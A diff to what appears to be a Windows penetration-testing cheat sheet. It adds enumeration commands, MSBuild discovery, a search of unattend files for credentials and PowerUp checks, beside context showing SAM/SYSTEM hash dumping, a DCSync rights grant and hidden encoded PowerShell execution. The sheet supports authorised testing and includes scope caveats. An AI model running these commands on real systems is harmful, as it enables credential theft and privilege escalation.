@@ -11,6 +11,15 @@ whoami /all                                                                     
 systeminfo                                                                                                                                       # show OS, patch, and domain info
 net accounts && net user && net user /domain                                                                                                     # enumerate account policy and users
 Get-LocalUser; Get-LocalGroup; Get-LocalGroupMember <GROUP>                                                                                      # enumerate local users and groups
+net localgroup Administrators                                                                                                                    # list local administrators
+netstat -na                                                                                                                                     # show numeric listening and established connections
+arp -a                                                                                                                                          # inspect this host's ARP neighbor cache
+ipconfig /displaydns                                                                                                                            # inspect the DNS resolver cache
+netsh advfirewall show allprofiles                                                                                                              # inspect firewall profile state
+Get-ChildItem Env:                                                                                                                               # show current environment variables
+Get-Content <FILE> | Select-String -SimpleMatch '<STRING>'                                                                                       # search file contents literally
+findstr /i /c:"<STRING>" <FILE>                                                                                                                 # case-insensitive literal text search
+findstr /i /r "<REGEX>" <FILE>                                                                                                                  # case-insensitive regular-expression search
 Get-Service                                                                                                                                      # list services
 Get-Process                                                                                                                                      # list running processes
 tree /f C:\Users\                                                                                                                                # list user profile files
@@ -35,6 +44,20 @@ monodis --output=<OUTPUT>.il <ASSEMBLY>.exe    # disassemble .NET assembly to IL
 ilspycmd -p -o <OUTPUT_DIR> <ASSEMBLY>.exe     # decompile .NET assembly to C# project
 ```
 
+### Find MSBuild
+
+```cmd
+where /r C:\Windows\Microsoft.NET MSBuild.exe
+where /r "C:\Program Files" MSBuild.exe
+where /r "C:\Program Files (x86)" MSBuild.exe
+```
+
+```powershell
+Get-ChildItem -Path C:\ -Filter MSBuild.exe -Recurse -ErrorAction SilentlyContinue
+```
+
+MSBuild project files can execute inline .NET tasks. Treat a project file as executable content and inspect it before building; first establish whether the relevant runtime and file path are present.
+
 ## Windows Credential Harvesting
 
 ```powershell
@@ -52,11 +75,16 @@ findstr /si password *.xml *.ini *.txt                                          
 Get-ChildItem -Path C:\ -Include *.kdbx -File -Recurse -ErrorAction SilentlyContinue                                                    # find KeePass databases
 Get-ChildItem -Path C:\Users\<USERNAME>\ -Include *.txt,*.pdf,*.xls,*.xlsx,*.doc,*.docx -File -Recurse -ErrorAction SilentlyContinue    # find user documents
 
+# Unattended setup files may contain provisioning credentials
+Get-ChildItem -Path C:\Windows\Panther,C:\Windows\System32\Sysprep,C:\Windows\Sysprep -Include unattend.xml,unattended.xml,sysprep.xml,sysprep.inf -File -Recurse -ErrorAction SilentlyContinue
+
 # Dump hashes
 reg save hklm\system system.hive                                # save SYSTEM hive
 reg save hklm\sam sam.hive                                      # save SAM hive
 impacket-secretsdump -sam sam.hive -system system.hive LOCAL    # dump local hashes from hives
 ```
+
+Review unattended-install files and backups for credential fields. A value may be base64-encoded rather than encrypted; distinguish encoding from protection and handle recovered credentials as sensitive.
 
 ## Windows Privilege Escalation
 
@@ -128,6 +156,15 @@ $Cred = New-Object System.Management.Automation.PSCredential('<DOMAIN>\<USERNAME
 Add-ObjectACL -PrincipalIdentity <USERNAME> -Credential $Cred -Rights DCSync                         # grant DCSync rights
 ```
 
+### PowerUp Enumeration
+
+```powershell
+Import-Module .\PowerUp.ps1
+Invoke-AllChecks    # enumerate common Windows privilege-escalation misconfigurations
+```
+
+Treat automated findings as leads. Confirm the service identity, writable path, trigger, and resulting privilege before attempting a change.
+
 ### Enable RDP / WinRM
 
 ```powershell
@@ -166,3 +203,5 @@ $Bytes = [System.Text.Encoding]::Unicode.GetBytes($Text)    # encode payload as 
 $EncodedText = [Convert]::ToBase64String($Bytes)            # base64 encode payload
 powershell -nop -w hidden -e $EncodedText                   # execute encoded PowerShell payload
 ```
+
+PowerShell remoting requires WinRM to be enabled and reachable; default ports are TCP/5985 (HTTP) and TCP/5986 (HTTPS). `Enable-PSRemoting` configures a listener and firewall rules, so use it only when that change is within the authorized test scope.
